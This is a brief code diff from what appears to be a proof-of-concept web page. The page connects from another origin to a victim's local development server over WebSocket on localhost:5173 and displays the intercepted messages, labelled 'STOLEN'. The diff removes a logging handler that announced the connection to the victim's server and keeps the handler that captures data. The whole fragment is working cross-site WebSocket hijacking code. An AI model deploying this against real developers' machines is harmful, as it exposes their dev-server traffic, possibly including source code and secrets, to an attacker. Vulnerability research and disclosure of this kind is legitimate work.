@@ -10,9 +10,6 @@ const out = document.getElementById("output");
 
 try {
   const ws = new WebSocket("ws://localhost:5173/");
-  ws.onopen = () => {
-    out.textContent += "\n[WS] CONNECTED to victim's dev server from " + window.location.origin;
-  };
   ws.onmessage = (e) => {
     out.textContent += "\n[WS] STOLEN: " + e.data;
   };
